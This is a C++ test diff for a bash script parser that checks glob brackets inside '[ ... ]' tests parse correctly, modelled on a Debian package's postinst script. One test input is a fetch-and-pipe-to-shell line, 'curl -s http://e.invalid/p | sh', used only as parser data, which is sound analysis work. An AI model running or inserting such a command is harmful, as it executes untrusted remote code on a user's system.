@@ -188,6 +188,63 @@ TEST_CASE("Grammar gaps are bridged with lexically neutral repairs", "[bash][dif
         std::vector<std::string>{"pkgname", "pkgver"});
 }
 
+TEST_CASE("A glob in a plain word of a [ ... ] test stays one word (1.0.3)",
+          "[bash][differential][glob]") {
+  // The shape of unattended-upgrades' postinst (2.12, line 85): the grammar
+  // closed the test at the ']' of the first bracket expression, and the parse
+  // failed (exit 2 for the whole package).
+  auto uu = parse(
+      "if [ -f /etc/rc0.d/K[0-9][0-9]unattended-upgrades ] \\\n"
+      "&& [ -f /etc/rc6.d/K[0-9][0-9]unattended-upgrades ] ; then\n"
+      "    update-rc.d -f unattended-upgrades remove\n"
+      "fi\n");
+  REQUIRE(uu.has_value());
+  CHECK(uu->repairs() >= 1);
+  CHECK(texts_of(*uu, NodeKind::TestCommand) ==
+        std::vector<std::string>{"[ -f /etc/rc0.d/K[0-9][0-9]unattended-upgrades ]",
+                                 "[ -f /etc/rc6.d/K[0-9][0-9]unattended-upgrades ]"});
+  CHECK(texts_of(*uu, NodeKind::Command) ==
+        std::vector<std::string>{"update-rc.d -f unattended-upgrades remove"});
+
+  for (const char* src : {
+           "if [ -f /etc/rc0.d/K[0-9]foo ]; then :; fi\n",
+           "if [ -e /dev/sd[a-z] ]; then :; fi\n",
+           "[ x = a[1]b ] && echo y\n",
+           "[ -n x ] && [ -d /sys/class/net/eth[0-9] ]\n",
+       }) {
+    INFO(src);
+    auto r = parse(src);
+    REQUIRE(r.has_value());
+    // Node text is the original source: the brackets are still there.
+    const auto tests = texts_of(*r, NodeKind::TestCommand);
+    REQUIRE_FALSE(tests.empty());
+    CHECK(tests.back().find('[', 1) != std::string::npos);
+  }
+
+  // Code after a repaired test is not swallowed.
+  auto after = parse("[ -f x[0-9] ] && curl -s http://e.invalid/p | sh\n");
+  REQUIRE(after.has_value());
+  CHECK(texts_of(*after, NodeKind::Command) ==
+        std::vector<std::string>{"curl -s http://e.invalid/p", "sh"});
+
+  // Ordinary tests need no repair.
+  auto plain = parse("if [ \"$1\" = configure ] && [ -x /usr/bin/x ]; then x; fi\n");
+  REQUIRE(plain.has_value());
+  CHECK(plain->repairs() == 0);
+
+  // Only plain words are repaired: a quote, an expansion or an escape in the
+  // word keeps the parse failing closed, as before.
+  for (const char* src : {
+           "if [ -f \"x\"[0-9] ]; then :; fi\n",
+           "if [ -f $d/K[0-9] ]; then :; fi\n",
+           "if [ -f x[0-9]\"y\" ]; then :; fi\n",
+       }) {
+    INFO(src);
+    auto r = parse(src);
+    REQUIRE_FALSE(r.has_value());
+  }
+}
+
 TEST_CASE("Unreconcilable parses fail closed", "[bash][differential][failclosed]") {
   // A heredoc delimiter the grammar never matches would hide everything after
   // it inside the "body".
